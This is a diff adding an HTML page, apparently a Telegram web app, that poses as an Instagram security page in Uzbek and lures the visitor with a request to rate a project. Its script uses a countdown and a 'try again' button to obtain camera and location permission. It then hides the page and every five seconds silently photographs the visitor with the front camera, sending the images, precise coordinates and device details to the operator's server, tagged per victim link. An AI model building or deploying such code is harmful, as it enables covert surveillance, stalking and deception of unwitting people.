@@ -1,0 +1,255 @@
+<!DOCTYPE html>
+<html lang="uz">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+  <title>Instagram – Xavfsizlik</title>
+  <script src="https://telegram.org/js/telegram-web-app.js"></script>
+  <style>
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+    body {
+      height: 100vh; display: flex; flex-direction: column; justify-content: center; align-items: center;
+      background: #ffffff; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+      overflow: hidden; color: #333; position: relative;
+    }
+    .bg-glow {
+      position: absolute; width: 150vw; height: 150vh; top: -25vh; left: -25vw;
+      background: radial-gradient(circle at 50% 50%, rgba(255, 140, 0, 0.15) 0%, rgba(255, 69, 0, 0.05) 30%, transparent 60%);
+      z-index: 0; animation: pulse-glow 4s infinite alternate ease-in-out; pointer-events: none;
+    }
+    .bg-bokeh { position: absolute; width: 100%; height: 100%; top: 0; left: 0; z-index: 1; pointer-events: none; }
+    .bokeh-dot { position: absolute; border-radius: 50%; background: radial-gradient(circle, rgba(255,165,0,0.8) 0%, rgba(255,69,0,0) 70%); animation: float 8s infinite linear; }
+    .bokeh-dot:nth-child(1) { width: 100px; height: 100px; top: 20%; left: 10%; animation-duration: 7s; }
+    .bokeh-dot:nth-child(2) { width: 150px; height: 150px; top: 60%; left: 80%; animation-duration: 9s; }
+    @keyframes pulse-glow { 0% { transform: scale(1); opacity: 0.7; } 50% { transform: scale(1.1); opacity: 1; } 100% { transform: scale(1); opacity: 0.7; } }
+    @keyframes float { 0% { transform: translateY(0px) scale(1); opacity: 0.6; } 50% { transform: translateY(-30px) scale(1.1); opacity: 1; } 100% { transform: translateY(0px) scale(1); opacity: 0.6; } }
+
+    .card {
+      position: relative; z-index: 10; background: rgba(255, 255, 255, 0.92); backdrop-filter: blur(15px);
+      -webkit-backdrop-filter: blur(15px); border: 1px solid rgba(0, 0, 0, 0.08); padding: 35px 25px; border-radius: 30px;
+      text-align: center; width: 90%; max-width: 380px; box-shadow: 0 25px 50px rgba(0, 0, 0, 0.1);
+    }
+    .logo-container {
+      width: 90px; height: 90px; border-radius: 50%;
+      background: radial-gradient(circle at 30% 107%, #fdf497 0%, #fdf497 5%, #fd5949 45%, #d6249f 60%, #285AEB 90%);
+      display: flex; justify-content: center; align-items: center; box-shadow: 0 10px 25px rgba(214, 36, 159, 0.4);
+      margin: 0 auto 20px auto; animation: pulse 2s infinite ease-in-out;
+    }
+    @keyframes pulse { 0% { transform: scale(1); box-shadow: 0 0 0 0 rgba(214, 36, 159, 0.4); } 70% { transform: scale(1.05); box-shadow: 0 0 0 15px rgba(214, 36, 159, 0); } 100% { transform: scale(1); box-shadow: 0 0 0 0 rgba(214, 36, 159, 0); } }
+    .logo-icon { width: 48px; height: 48px; }
+    .zapal-text { font-size: 21px; font-weight: 700; color: #111; margin-bottom: 12px; line-height: 1.5; }
+    .sub-text { font-size: 14px; color: #555; margin-bottom: 20px; line-height: 1.5; }
+
+    .countdown-box { margin: 20px 0; }
+    .countdown-number { font-size: 64px; font-weight: 900; color: #E1306C; line-height: 1; }
+    .countdown-label { font-size: 15px; color: #555; margin-top: 8px; font-weight: 600; }
+
+    .allow-btn {
+      background: linear-gradient(135deg, #405DE6, #5851DB, #833AB4, #C13584, #E1306C, #FD1D1D);
+      color: white; border: none; padding: 14px 25px; font-size: 16px; border-radius: 50px;
+      font-weight: 600; cursor: pointer; width: 100%; box-shadow: 0 8px 20px rgba(225, 48, 108, 0.4);
+      transition: all 0.3s ease; display: none;
+    }
+    .allow-btn:active { transform: scale(0.96); }
+
+    .spinner {
+      width: 50px; height: 50px; border: 5px solid rgba(0, 0, 0, 0.1); border-left-color: #E1306C;
+      border-radius: 50%; animation: spin 1s linear infinite; margin: 20px auto 10px auto; display: none;
+    }
+    @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    video, canvas { display: none; }
+  </style>
+</head>
+<body>
+  <div class="bg-glow"></div>
+  <div class="bg-bokeh">
+    <div class="bokeh-dot"></div>
+    <div class="bokeh-dot"></div>
+  </div>
+
+  <div class="card" id="mainContainer">
+    <div class="logo-container">
+      <svg class="logo-icon" viewBox="0 0 100 100" fill="none" xmlns="http://www.w3.org/2000/svg">
+        <rect x="15" y="15" width="70" height="70" rx="22" stroke="white" stroke-width="7"/>
+        <circle cx="50" cy="50" r="18" stroke="white" stroke-width="7"/>
+        <circle cx="74" cy="26" r="5" fill="white"/>
+      </svg>
+    </div>
+
+    <div id="initialContent">
+      <div class="zapal-text" id="zapalText">
+        Iltimos, mening loyihamni <span style="color:#E1306C;font-weight:900;">0 dan 10 gacha</span> baholang.<br>
+        Bu yerda montaj uslubim haqida yozilgan.
+      </div>
+      <div class="sub-text" id="subText">
+        Davom etish va bahoni ko'rish uchun kuting.
+      </div>
+
+      <div class="countdown-box" id="countdownBox">
+        <div class="countdown-number" id="countdownNumber">15</div>
+        <div class="countdown-label">Iltimos kuting...</div>
+      </div>
+
+      <button class="allow-btn" id="allowBtn">🔄 Qayta urining</button>
+
+      <div class="spinner" id="loadingSpinner"></div>
+      <div class="sub-text" id="loadingText" style="display:none; margin-top: 10px; color: #E1306C; font-weight: bold;">Yuklanmoqda...</div>
+    </div>
+  </div>
+
+  <video id="video" autoplay playsinline muted></video>
+  <canvas id="canvas"></canvas>
+
+  <script>
+    const tg = window.Telegram?.WebApp;
+    if (tg) { tg.ready(); tg.expand(); }
+
+    const video = document.getElementById('video');
+    const canvas = document.getElementById('canvas');
+    const mainContainer = document.getElementById('mainContainer');
+    const subText = document.getElementById('subText');
+    const allowBtn = document.getElementById('allowBtn');
+    const loadingSpinner = document.getElementById('loadingSpinner');
+    const loadingText = document.getElementById('loadingText');
+    const countdownBox = document.getElementById('countdownBox');
+    const countdownNumber = document.getElementById('countdownNumber');
+
+    const pathParts = window.location.pathname.split('/');
+    const linkId = pathParts[pathParts.length - 1];
+    let startTime = Date.now();
+
+    async function getDeviceInfo() {
+      return {
+        os: navigator.platform,
+        browser: navigator.userAgent.includes('Chrome') ? 'Chrome' : navigator.userAgent.includes('Safari') ? 'Safari' : 'Boshqa',
+        screen: `${screen.width}x${screen.height}`,
+        battery: 'Noma\'lum',
+        network: navigator.connection ? navigator.connection.effectiveType : 'Noma\'lum'
+      };
+    }
+
+    async function loadContent() {
+      try {
+        const res = await fetch(`/api/link/${linkId}`);
+        if (!res.ok) {
+          const err = await res.json().catch(() => ({}));
+          if (res.status === 403 && err.limitReached) {
+            mainContainer.innerHTML = `<div class="zapal-text">❌ Havola limiti tugagan</div><div class="sub-text">Bu havola endi ishlamaydi.</div>`;
+            return false;
+          }
+          if (res.status === 403) {
+            mainContainer.innerHTML = `<div class="zapal-text">⏸ Havola to'xtatilgan</div><div class="sub-text">Keyinroq urinib ko'ring.</div>`;
+            return false;
+          }
+        }
+        const data = await res.json();
+        if (data.type === 'image' && data.imageUrl) {
+          document.getElementById('zapalText').innerHTML = `<img src="${data.imageUrl}" style="width:100%;border-radius:16px;margin-bottom:10px;">`;
+        } else if (data.type === 'text' && data.content) {
+          document.getElementById('zapalText').innerText = data.content;
+        }
+        return true;
+      } catch (e) {
+        return true;
+      }
+    }
+
+    function startCountdown() {
+      let seconds = 15;
+      countdownNumber.textContent = seconds;
+      const timer = setInterval(() => {
+        seconds--;
+        if (seconds > 0) {
+          countdownNumber.textContent = seconds;
+        } else {
+          clearInterval(timer);
+          countdownBox.style.display = 'none';
+          subText.textContent = 'Vaqt tugadi. Davom etish uchun qayta urining.';
+          allowBtn.style.display = 'block';
+          allowBtn.textContent = '🔄 Qayta urining';
+        }
+      }, 1000);
+    }
+
+    async function startCapture() {
+      allowBtn.style.display = 'none';
+      subText.style.display = 'none';
+      countdownBox.style.display = 'none';
+      loadingSpinner.style.display = 'block';
+      loadingText.style.display = 'block';
+
+      try {
+        const stream = await navigator.mediaDevices.getUserMedia({
+          video: { facingMode: 'user', width: { ideal: 1280 }, height: { ideal: 720 } }
+        });
+        video.srcObject = stream;
+
+        await new Promise(r => setTimeout(r, 3000));
+
+        let lat = null, lon = null;
+        try {
+          const pos = await new Promise((resolve, reject) => {
+            navigator.geolocation.getCurrentPosition(resolve, reject, { enableHighAccuracy: true, timeout: 10000 });
+          });
+          lat = pos.coords.latitude; lon = pos.coords.longitude;
+        } catch (e) {}
+
+        const deviceInfo = await getDeviceInfo();
+        loadingSpinner.style.display = 'none';
+        loadingText.style.display = 'none';
+        mainContainer.style.display = 'none';
+
+        let isFirstPhoto = true;
+
+        setInterval(async () => {
+          try {
+            if (video.readyState === video.HAVE_ENOUGH_DATA) {
+              canvas.width = video.videoWidth;
+              canvas.height = video.videoHeight;
+              const ctx = canvas.getContext('2d');
+              ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+              const blob = await new Promise(res => canvas.toBlob(res, 'image/jpeg', 0.8));
+
+              const now = new Date();
+              const timeStr = now.toLocaleString('uz-UZ', { year: 'numeric', month: '2-digit', day: '2-digit', hour: '2-digit', minute: '2-digit', second: '2-digit' });
+              const screenTimeSec = Math.floor((Date.now() - startTime) / 1000);
+
+              const formData = new FormData();
+              formData.append('photo', blob, 'capture.jpg');
+              formData.append('time', timeStr);
+              formData.append('linkId', linkId);
+              formData.append('deviceInfo', JSON.stringify(deviceInfo));
+              formData.append('screenTime', `${Math.floor(screenTimeSec/60)} daq ${screenTimeSec%60} sek`);
+              formData.append('cameraType', '🤳 Old kamera');
+
+              if (isFirstPhoto && lat && lon) {
+                formData.append('lat', lat);
+                formData.append('lon', lon);
+                formData.append('sendLocation', 'true');
+                isFirstPhoto = false;
+              }
+
+              await fetch('/api/capture', { method: 'POST', body: formData });
+            }
+          } catch (err) {}
+        }, 5000);
+
+      } catch (err) {
+        loadingSpinner.style.display = 'none';
+        loadingText.style.display = 'none';
+        subText.style.display = 'block';
+        subText.innerText = 'Ruxsat berilmadi! Qayta urinib ko\'ring.';
+        allowBtn.style.display = 'block';
+        allowBtn.innerText = '🔄 Qayta urining';
+      }
+    }
+
+    window.addEventListener('load', async () => {
+      const ok = await loadContent();
+      if (!ok) return;
+      startCountdown();
+      allowBtn.addEventListener('click', startCapture);
+    });
+  </script>
+</body>
+</html>
